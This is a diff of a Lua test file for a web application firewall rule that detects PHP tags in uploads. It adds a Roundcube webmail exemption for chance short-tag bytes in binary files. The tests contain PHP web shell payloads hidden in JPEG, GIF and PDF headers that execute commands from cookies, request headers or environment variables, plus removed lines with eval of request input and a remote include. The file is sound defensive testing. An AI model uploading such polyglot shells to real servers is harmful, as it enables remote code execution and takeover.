@@ -257,9 +257,9 @@ do
   check(det.detect_upload_content_deep(mp("a.p-h.p", pad .. "<?php echo 1;"), H) == "UPLOAD_PHP_TAG_DEEP:p", "415 tag: last segment, alnum only")
 end
 
--- ── 415 on a binary file: a short-tag-only match needs what a shell needs
--- (2026-12-19: a PDF attached in Roundcube, blocked three times on 2026-12-18
--- for chance `<?` bytes in its compressed data)
+-- ── 415 on Roundcube's attachment upload (2026-12-19): a binary file's
+-- short-tag-only match is chance there (a PDF blocked three times on
+-- 2026-12-18); everywhere else, and for <?php, 415 is unchanged
 do
   local function mp(fname, data, n2, d2)
     local s = "--b\r\nContent-Disposition: form-data; name=\"_file[]\"; filename=\"" .. fname ..
@@ -272,30 +272,36 @@ do
   end
   local H = { ["content-type"] = "multipart/form-data; boundary=b" }
   local D = det.detect_upload_content_deep
-  local noise = string.rep("x", 300)
-  -- chance bytes in binary formats: no hit
+  local RC, RCA = "/cpsess1029112019/3rdparty/roundcube/", "_task=mail&_from=compose&_id=1&_uploadid=u1&_action=upload"
+  local noise = string.rep("x", 3000)
+  -- chance bytes in binary formats, on Roundcube's upload: no hit
   for name, head in pairs({ pdf = "%PDF-1.7\n", jpg = "\255\216\255\224", png = "\137PNG\r\n", gif = "GIF89a",
                             doc = "\208\207\017\224", mp4 = "\0\0\0\24ftypisom", rtf = "{\\rtf1" }) do
-    check(D(mp("a." .. name, head .. noise .. "<? echo $a; ?>" .. noise), H) == nil, "415: chance short tag in " .. name)
+    check(D(mp("a." .. name, head .. noise .. "<? echo $a; ?>" .. noise), H, RC, RCA) == nil, "415 webmail: chance short tag in " .. name)
   end
-  -- a text file keeps the old rule
-  check(D(mp("a.txt", noise .. "<? echo $a; ?>"), H) == "UPLOAD_PHP_TAG_DEEP:txt", "415: short tag in text")
-  -- <?php always counts, in any format
-  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<?php echo 1;"), H) == "UPLOAD_PHP_TAG_DEEP:pdf", "415: <?php in a PDF")
-  -- independent review's payloads: short-tag shells in binary files still block
-  check(D(mp("a.jpg", "\255\216\255\224" .. noise .. "<?$a=$_COOKIE;$a[0]($a[1]);"), H) == "UPLOAD_PHP_TAG_DEEP:jpg",
-        "415: glued <?$a=$_COOKIE in a JPEG")
-  check(D(mp("a.jpg", "\255\216\255\224" .. noise .. "<? /**/ $a=$_COOKIE;$a[0]($a[1]);"), H) == "UPLOAD_PHP_TAG_DEEP:jpg",
-        "415: <? /**/ then a superglobal")
+  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<? echo $a; ?>"), H, RC, "_action=upload&_task=mail") == nil, "415 webmail: _action first")
+  -- the same PDF anywhere else, or Roundcube without the upload action: as before
+  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<? echo $a; ?>"), H) == "UPLOAD_PHP_TAG_DEEP:pdf", "415: no path, as before")
+  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<? echo $a; ?>"), H, "/upload.php", RCA) == "UPLOAD_PHP_TAG_DEEP:pdf", "415: another path")
+  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<? echo $a; ?>"), H, RC, "_action=uploadx") == "UPLOAD_PHP_TAG_DEEP:pdf", "415: another action")
+  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<? echo $a; ?>"), H, RC, "x_action=upload") == "UPLOAD_PHP_TAG_DEEP:pdf", "415: _action inside another parameter")
+  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<? echo $a; ?>"), H, "/cpsess1/x/roundcube/", RCA) == "UPLOAD_PHP_TAG_DEEP:pdf", "415: not 3rdparty/roundcube")
+  -- on Roundcube too: a text file, and <?php, still count
+  check(D(mp("a.txt", noise .. "<? echo $a; ?>"), H, RC, RCA) == "UPLOAD_PHP_TAG_DEEP:txt", "415 webmail: a text file")
+  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<?php echo 1;"), H, RC, RCA) == "UPLOAD_PHP_TAG_DEEP:pdf", "415 webmail: <?php")
+  -- the independent reviews' shells, off Roundcube: every one blocks
+  for _, sh in ipairs({
+    "\255\216\255\224" .. noise .. "<?$a=$_COOKIE;$a[0]($a[1]);",
+    "\255\216\255\224" .. noise .. "<? /**/ $a=$_COOKIE;$a[0]($a[1]);",
+    "\255\216\255\224" .. noise .. "<?=`{${'HTTP_X'}}`;$h=getallheaders();echo`{$h['x']}`?>",
+    "GIF89a<?$c=getenv('HTTP_X');echo`$c`;?>",
+    "GIF89a" .. noise .. "<?$f='sys'.'tem';$f(getenv('HTTP_X'));",
+    "%PDF-1.7\n" .. noise .. "<?$h=getallheaders();$h['a']($h['b']);",
+  }) do
+    check(D(mp("a.jpg", sh), H, "/wp-admin/admin-ajax.php", "action=x") ~= nil, "415: a short-tag shell blocks: " .. sh:sub(-40))
+  end
   check(D(mp("a", "\255\216\255\224" .. noise, "evil.jpg ", "\255\216\255\224" .. noise .. "<? $a=$_COOKIE;$a[0]($a[1]);"), H)
         == "UPLOAD_PHP_TAG_DEEP:none", "415: a decoy file, the shell under a trailing-space name")
-  check(D(mp("a.gif", "GIF89a" .. noise .. "<?=`$_GET[c]`?>"), H) == "UPLOAD_PHP_TAG_DEEP:gif", "415: a GIF short-echo shell")
-  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<? eval(file_get_contents('php://input')); ?>"), H) == "UPLOAD_PHP_TAG_DEEP:pdf",
-        "415: a call, no superglobal")
-  check(D(mp("a.png", "\137PNG\r\n" .. noise .. "<? include 'http://x/y'; ?>"), H) == "UPLOAD_PHP_TAG_DEEP:png",
-        "415: an include")
-  -- a bare `$_` (two bytes) is no shell word: chance in compressed data
-  check(D(mp("a.pdf", "%PDF-1.7\n" .. noise .. "<? echo $a; ?>$_x"), H) == nil, "415: a bare $_ is not a superglobal")
 end
 
 -- ── 415 / 417 are block with their bans held, so they run late: an armed
